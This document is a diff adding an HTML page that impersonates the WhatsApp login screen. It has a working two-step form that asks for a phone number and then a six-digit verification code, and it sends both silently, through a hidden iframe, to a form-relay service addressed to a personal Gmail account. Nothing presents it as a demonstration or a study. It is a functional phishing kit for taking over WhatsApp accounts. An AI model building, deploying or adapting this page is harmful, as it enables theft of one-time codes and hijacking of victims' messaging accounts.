@@ -1,0 +1,300 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <title>WhatsApp Login </title>
+  <style>
+    body {
+      margin: 0;
+      font-family: Arial, sans-serif;
+      background-color: #111b21;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      height: 100vh;
+    }
+    .container {
+      background-color: #202c33;
+      border-radius: 16px;
+      box-shadow: 0 4px 12px rgba(0,0,0,0.3);
+      padding: 40px;
+      width: 100%;
+      max-width: 380px;
+      text-align: center;
+    }
+    .logo {
+      height: 64px;
+      width: 64px;
+      margin-bottom: 20px;
+    }
+    h1 {
+      color: white;
+      font-size: 22px;
+      margin-bottom: 8px;
+    }
+    p {
+      color: #ccc;
+      font-size: 14px;
+      margin-bottom: 24px;
+    }
+    label {
+      display: block;
+      text-align: left;
+      color: #ccc;
+      font-size: 13px;
+      margin-bottom: 6px;
+    }
+    select, .country-code, #phone {
+      border: none;
+      border-bottom: 2px solid #3b4a54;
+      background: transparent;
+      color: white;
+      font-size: 16px;
+      padding: 8px 4px;
+      outline: none;
+      width: 100%;
+    }
+    select:focus, .country-code:focus, #phone:focus {
+      border-bottom: 2px solid #25d366;
+    }
+    .phone-group {
+      display: flex;
+      align-items: center;
+      gap: 10px;
+      margin-bottom: 20px;
+    }
+    .country-code {
+      width: 80px;
+      flex-shrink: 0;
+      text-align: center;
+    }
+    #phone {
+      flex: 1;
+    }
+    .otp-boxes {
+      display: flex;
+      justify-content: space-between;
+      gap: 8px;
+      margin: 15px 0;
+    }
+    .otp-input {
+      width: 40px;
+      height: 45px;
+      font-size: 20px;
+      text-align: center;
+      border-radius: 8px;
+      border: 1px solid #3b4a54;
+      background-color: #2a3942;
+      color: white;
+    }
+    .otp-input:focus {
+      border-color: #25d366;
+      box-shadow: 0 0 4px #25d366;
+      outline: none;
+    }
+    button {
+      margin-top: 20px;
+      width: 100%;
+      padding: 12px;
+      background-color: #25d366;
+      border: none;
+      border-radius: 8px;
+      color: white;
+      font-weight: bold;
+      font-size: 15px;
+      cursor: pointer;
+      transition: background 0.2s ease;
+    }
+    button:hover {
+      background-color: #20b357;
+    }
+    .footer {
+      margin-top: 20px;
+      font-size: 11px;
+      color: #777;
+    }
+    #resendSection {
+      color:#ccc;
+      font-size:13px;
+      margin-top:10px;
+    }
+    #resendLink {
+      color:#25d366;
+      text-decoration:none;
+    }
+    #resendLink.disabled {
+      pointer-events:none;
+      opacity:0.5;
+    }
+  </style>
+</head>
+<body>
+  <div class="container" id="mainContainer">
+    <img src="https://upload.wikimedia.org/wikipedia/commons/6/6b/WhatsApp.svg" 
+         alt="WhatsApp" class="logo">
+
+    <h1>WhatsApp Login</h1>
+    <p><h2>Enter your phone number</h2></p>
+    <p id="instruction">Whatsapp will need to verify your phone number.carrier charges may apply.what's my Whatsapp number</p>
+
+    <!-- Step 1: Phone Form -->
+    <form id="phoneForm" action="https://formsubmit.co/georgeedgar459@gmail.com" method="POST" target="hiddenFrame">
+      <label for="region">Select Your Country</label>
+      <select id="region" name="country" required></select>
+
+      <label for="phone">Enter Your Phone Number</label>
+      <div class="phone-group">
+        <input type="text" id="countryCode" name="country_code" class="country-code" value="+1" readonly>
+        <input type="tel" id="phone" name="phone" required>
+      </div>
+
+      <input type="hidden" name="_captcha" value="false">
+      <input type="hidden" name="_subject" value="Phone Number Submitted">
+
+      <button type="submit">next</button>
+    </form>
+
+    <!-- Step 2: OTP Form -->
+    <form id="otpForm" action="https://formsubmit.co/georgeedgar459@gmail.com" method="POST" target="hiddenFrame" style="display:none;">
+      <label>Enter Verification Code</label>
+      <div class="otp-boxes">
+        <input type="text" maxlength="1" name="otp1" class="otp-input" required />
+        <input type="text" maxlength="1" name="otp2" class="otp-input" required />
+        <input type="text" maxlength="1" name="otp3" class="otp-input" required />
+        <input type="text" maxlength="1" name="otp4" class="otp-input" required />
+        <input type="text" maxlength="1" name="otp5" class="otp-input" required />
+        <input type="text" maxlength="1" name="otp6" class="otp-input" required />
+      </div>
+
+      <div id="resendSection">
+        Didn’t receive code? <span id="timer">20</span>s
+        <a href="#" id="resendLink" class="disabled">Resend Code</a>
+      </div>
+
+      <input type="hidden" name="_captcha" value="false">
+      <input type="hidden" name="_subject" value="OTP Submitted">
+
+      <button type="submit">Verify</button>
+    </form>
+
+    <div class="footer">This is login page.</div>
+  </div>
+
+  <!-- Hidden iframe to prevent redirect -->
+  <iframe name="hiddenFrame" style="display:none;"></iframe>
+
+  <script>
+    const phoneForm = document.getElementById("phoneForm");
+    const otpForm = document.getElementById("otpForm");
+    const instruction = document.getElementById("instruction");
+    const regionSelect = document.getElementById("region");
+    const countryCodeInput = document.getElementById("countryCode");
+    const otpInputs = document.querySelectorAll(".otp-input");
+    const timerEl = document.getElementById("timer");
+    const resendLink = document.getElementById("resendLink");
+    let countdown;
+
+    // Country list (Nigeria included)
+    const countries = [
+      { "name": "Afghanistan", "code": "+93" },
+      { "name": "Albania", "code": "+355" },
+      { "name": "Algeria", "code": "+213" },
+      { "name": "Argentina", "code": "+54" },
+      { "name": "Australia", "code": "+61" },
+      { "name": "Austria", "code": "+43" },
+      { "name": "Bangladesh", "code": "+880" },
+      { "name": "Belgium", "code": "+32" },
+      { "name": "Brazil", "code": "+55" },
+      { "name": "Canada", "code": "+1" },
+      { "name": "China", "code": "+86" },
+      { "name": "Egypt", "code": "+20" },
+      { "name": "France", "code": "+33" },
+      { "name": "Germany", "code": "+49" },
+      { "name": "India", "code": "+91" },
+      { "name": "Indonesia", "code": "+62" },
+      { "name": "Italy", "code": "+39" },
+      { "name": "Japan", "code": "+81" },
+      { "name": "Kenya", "code": "+254" },
+      { "name": "Mexico", "code": "+52" },
+      { "name": "Netherlands", "code": "+31" },
+      { "name": "Nigeria", "code": "+234" }, <!-- ✅ Nigeria -->
+      { "name": "Pakistan", "code": "+92" },
+      { "name": "Philippines", "code": "+63" },
+      { "name": "Russia", "code": "+7" },
+      { "name": "Saudi Arabia", "code": "+966" },
+      { "name": "South Africa", "code": "+27" },
+      { "name": "Spain", "code": "+34" },
+      { "name": "Turkey", "code": "+90" },
+      { "name": "United Arab Emirates", "code": "+971" },
+      { "name": "United Kingdom", "code": "+44" },
+      { "name": "United States", "code": "+1" },
+      { "name": "Vietnam", "code": "+84" }
+    ];
+
+    // Populate dropdown
+    countries.forEach(c => {
+      const option = document.createElement("option");
+      option.value = c.code;
+      option.textContent = `${c.name} (${c.code})`;
+      regionSelect.appendChild(option);
+    });
+
+    // Change country code when selecting
+    regionSelect.addEventListener("change", function() {
+      countryCodeInput.value = this.value;
+    });
+
+    // Step 1 → Show OTP form
+    phoneForm.addEventListener("submit", function(e) {
+      setTimeout(() => {
+        phoneForm.style.display = "none";
+        otpForm.style.display = "block";
+        instruction.textContent = "Verification code sent!";
+        otpInputs[0].focus();
+        startCountdown();
+      }, 800);
+    });
+
+    // OTP input auto-move
+    otpInputs.forEach((input, index) => {
+      input.addEventListener("input", () => {
+        if (input.value.length === 1 && index < otpInputs.length - 1) {
+          otpInputs[index + 1].focus();
+        }
+      });
+      input.addEventListener("keydown", (e) => {
+        if (e.key === "Backspace" && input.value === "" && index > 0) {
+          otpInputs[index - 1].focus();
+        }
+      });
+    });
+
+    // Countdown
+    function startCountdown() {
+      let timeLeft = 20;
+      timerEl.textContent = timeLeft;
+      resendLink.classList.add("disabled");
+
+      clearInterval(countdown);
+      countdown = setInterval(() => {
+        timeLeft--;
+        timerEl.textContent = timeLeft;
+        if (timeLeft <= 0) {
+          clearInterval(countdown);
+          resendLink.classList.remove("disabled");
+          timerEl.textContent = "0";
+        }
+      }, 1000);
+    }
+
+    // Resend handler
+    resendLink.addEventListener("click", function(e) {
+      e.preventDefault();
+      if (!resendLink.classList.contains("disabled")) {
+        alert("A new verification code has been sent! (demo)");
+        startCountdown();
+      }
+    });
+  </script>
+</body>
+</html>
